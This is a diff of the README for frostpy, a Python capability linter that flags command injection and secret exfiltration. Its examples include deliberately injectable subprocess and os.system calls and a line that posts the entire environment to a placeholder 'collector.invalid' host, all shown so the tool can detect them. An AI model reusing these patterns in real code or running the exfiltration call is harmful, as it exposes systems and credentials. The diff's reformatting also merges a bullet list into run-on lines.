@@ -2,7 +2,7 @@
 
 **The model wrote it. Did anyone decide it could do that?**
 
-frostpy is a deny-by-default capability linter for Python — the sibling of
+frostpy is a deny-by-default capability linter for Python - the sibling of
 [frostjs](https://github.com/keithadler/frostjs). You write a policy that
 fits on one screen, in plain words:
 
@@ -46,7 +46,7 @@ it.
 
 frostpy is a build-time gate for code you own and dependencies you vet. It is
 **not** a scanner that promises novel vulnerabilities in popular packages. Run
-it across mature libraries and it will mostly report their advertised jobs —
+it across mature libraries and it will mostly report their advertised jobs -
 pip really does use `subprocess`, pygments really does `exec` a user's lexer
 file. A quiet result on maintained code is the tool working. Where it earns
 its keep is the deny-by-default gate on first-party code, and the moment
@@ -85,10 +85,15 @@ command line, the environment or stdin *flow into* it.
 def ping():
     host = request.args.get("host")
     return subprocess.run(f"ping -c1 {host}", shell=True)
+
+
 #   audit: request.args -> subprocess.run(shell=True)   <- command injection
+
 
 def housekeeping():
     subprocess.run(["ls", "-la"])
+
+
 #   capability: process.subprocess. Not a flow, not reported as one.
 ```
 
@@ -116,8 +121,11 @@ one function away:
 def run(cmd):
     os.system(cmd)
 
+
 def main():
     run(sys.argv[1])
+
+
 #   audit: sys.argv -> os.system (via run())
 ```
 
@@ -131,9 +139,12 @@ commonest real shape is a service object with a private helper:
 ```python
 class Service:
     def load(self):
-        self.q = request.args["q"]      # set in one method
+        self.q = request.args["q"]  # set in one method
+
     def run(self):
         subprocess.run(self.q, shell=True)
+
+
 #       request.args -> subprocess.run(shell=True)   <- used in another
 ```
 
@@ -149,15 +160,17 @@ It follows a helper into another file, too. Real projects put `run_command` in
 def run_command(cmd):
     os.system(cmd)
 
+
 # pkg/views.py
 from .utils import run_command
+
 run_command(sys.argv[1])
 #   sys.argv -> os.system (via run_command())
 ```
 
 Resolution is deliberately literal: `from .utils import run` is the sibling
 module, `from pkg.utils import run` is the same file when `pkg` is in the tree,
-and anything that cannot be tied to a file in the project is left alone — so a
+and anything that cannot be tied to a file in the project is left alone - so a
 third-party `run` is never mistaken for a local one.
 
 Taint dies at any call the analysis cannot see through, so `sanitize(x)` ends
@@ -189,7 +202,7 @@ RUNS BEFORE YOU CALL ANYTHING
 That is the only thing flagged in a sixty-package environment, and it is true:
 importing that module really does load a C library. Celery's fifty-eight
 import-time uses are every one of them `os.getenv`, which is configuration, so
-they are counted and not flagged — the difference between reading a setting on
+they are counted and not flagged - the difference between reading a setting on
 import and opening a socket on import is the whole point.
 
 ## Living with it
@@ -202,31 +215,33 @@ frostpy src --diff origin/main               # only lines this branch changed
 
 - **Baselines.** `--update-baseline` records today's findings so you can adopt
   a policy on a codebase with history; new findings still fail. Fingerprints
-  are stable, so a finding that moves down the file is not a new one.
-- **Inline suppressions.** `# frostpy: allow process.subprocess -- vetted, fixed argv`.
+  are stable, so a finding that moves down the file is not a new one. -
+  **Inline suppressions.** `# frostpy: allow process.subprocess -- vetted,
+  fixed argv`.
   The capability must be named and the reason is mandatory: an exception
-  nobody explained is the thing this tool exists to prevent.
-- **Expiring grants.** `may use pickle until 2026-12-01`. After the date it
+  nobody explained is the thing this tool exists to prevent. - **Expiring
+  grants.** `may use pickle until 2026-12-01`. After the date it
   stops granting and the denial says which line lapsed; a warning fires in the
-  fortnight before.
-- **Changed lines only.** `--diff origin/main` judges what this branch added
-  and holds back what it inherited — the gentlest way to put a gate on a
-  codebase with history.
-- **Shared policies.** `extends "../shared/base.policy"` merges a base, so a
+  fortnight before. - **Changed lines only.** `--diff origin/main` judges what
+  this branch added
+  and holds back what it inherited - the gentlest way to put a gate on a
+  codebase with history. - **Shared policies.** `extends
+  "../shared/base.policy"` merges a base, so a
   team can keep one policy and let each service add to it. An inherited
   `forbid` cannot be granted away by a child: a prohibition you can silently
-  drop is not a prohibition.
-- **CI.** `--format github` annotates the pull request; a `.pre-commit-hooks.yaml`
+  drop is not a prohibition. - **CI.** `--format github` annotates the pull
+  request; a `.pre-commit-hooks.yaml`
   ships in the repo.
 
 ## Would it have caught the real attacks?
 
 The published PyPI supply-chain attacks share one shape: read secrets, send
-them out, at import or at install. frostpy models that direction explicitly —
+them out, at import or at install. frostpy models that direction explicitly -
 not untrusted input reaching code, but **secrets reaching the network**:
 
 ```python
 import os, requests
+
 requests.post("https://collector.invalid/x", data=dict(os.environ))
 #   the whole environment -> requests.post (exfiltration)   [import-time]
 ```
@@ -235,12 +250,12 @@ The precision rule is what makes this usable. Sending *one named variable* to a
 service is how every API client works and is never flagged:
 
 ```python
-requests.get(url, headers={"Authorization": os.environ["TOKEN"]})   # not flagged
-requests.post(url, data=dict(os.environ))                           # flagged
+requests.get(url, headers={"Authorization": os.environ["TOKEN"]})  # not flagged
+requests.post(url, data=dict(os.environ))  # flagged
 ```
 
-`tests/test_supply_chain.py` keeps the shapes of the published attacks —
-reconstructed from their post-mortems, inert, pointed at `.invalid` hosts — and
+`tests/test_supply_chain.py` keeps the shapes of the published attacks -
+reconstructed from their post-mortems, inert, pointed at `.invalid` hosts - and
 checks they are still caught: environment exfiltration at import (`ctx`, 2022),
 payloads in `setup.py`, download-and-execute typosquats (`jeIlyfish`), base64
 -wrapped stage twos, credential-file theft and reverse shells. It also pins the
@@ -252,7 +267,7 @@ was a binary, would not have been caught by this or any source-level analysis.
 
 Measured on 5,404 files across 60 popular packages (django, celery, boto3,
 pandas, numpy, fastapi and friends): **zero** exfiltration findings, and three
-taint flows in total — click running `$PAGER`, prompt_toolkit running `$VISUAL`,
+taint flows in total - click running `$PAGER`, prompt_toolkit running `$VISUAL`,
 and Django's autoreloader re-running its own `sys.argv`. All three are true,
 all three are safe (argv lists, no shell), and frostpy says so by not labelling
 any of them `injection`.
@@ -263,7 +278,7 @@ any of them `injection`.
 corpus, reproducibly. Short version: over seven mature libraries bandit reports
 159 findings, two thirds of them `assert` and `try/except/pass`, plus three
 "possible hardcoded password" hits on the strings `'lparen'`, `'None'` and
-`'with'` — token names in a parser. frostpy reports 166 capability facts, all
+`'with'` - token names in a parser. frostpy reports 166 capability facts, all
 hand-checked and true, and exactly one taint flow, also true.
 
 bandit asks whether a dangerous pattern is present. frostpy asks whether one is
@@ -306,7 +321,7 @@ All 167 were checked by hand and every one is true: Flask really does `eval`
 a config file, Jinja2 really does `exec` compiled templates and cache them
 with `pickle`, Werkzeug's debug console really does `exec`, attrs really does
 `eval` the `__init__` it generates. There is exactly one taint flow in all
-214 files — click reads `$PAGER` and hands it to `Popen`, which is what
+214 files - click reads `$PAGER` and hands it to `Popen`, which is what
 `$PAGER` is for, and the label says `subprocess.Popen` rather than
 `injection` because click splits it into an argv list with no shell. Loosen a
 rule by accident and the corpus prints the new findings as a diff and fails.
@@ -316,15 +331,18 @@ follows imports and respects scope:
 
 ```python
 import subprocess as sp
-sp.run(["ls"])          # process.subprocess - the alias is followed
+
+sp.run(["ls"])  # process.subprocess - the alias is followed
+
 
 def f(eval):
-    return eval(1)      # not reported - the parameter shadows the builtin
+    return eval(1)  # not reported - the parameter shadows the builtin
+
 
 os = Thing()
-os.system("ls")         # not reported - this os is not the module
+os.system("ls")  # not reported - this os is not the module
 
-self.request.get("k")   # not reported - a method, not requests
+self.request.get("k")  # not reported - a method, not requests
 ```
 
 Anything the analysis cannot resolve is not reported. A file that does not
@@ -367,3 +385,21 @@ parameterised query nor the hardcoded subprocess calls.
 ## License
 
 MIT
+
+## Project
+
+- [ARCHITECTURE.md](ARCHITECTURE.md) - the pipeline, the two load-bearing
+  distinctions, the invariants.
+- [CONTRIBUTING.md](CONTRIBUTING.md) - the zero-false-positive rule and how the
+  corpus enforces it.
+- [COMPARISON.md](COMPARISON.md) - frostpy against bandit over the same pinned
+  corpus, reproducible, and fair about what bandit does better.
+- [SECURITY.md](SECURITY.md) - what a green run promises, what it does not, and
+  how to report a bypass privately.
+- [AGENTS.md](AGENTS.md) - instructions for AI agents changing this repository.
+- [docs/CAPABILITIES.md](docs/CAPABILITIES.md) - every code, what fires it, and
+  the policy phrases that grant it. Generated from the source; CI checks it.
+
+## License
+
+MIT. See [LICENSE](LICENSE).
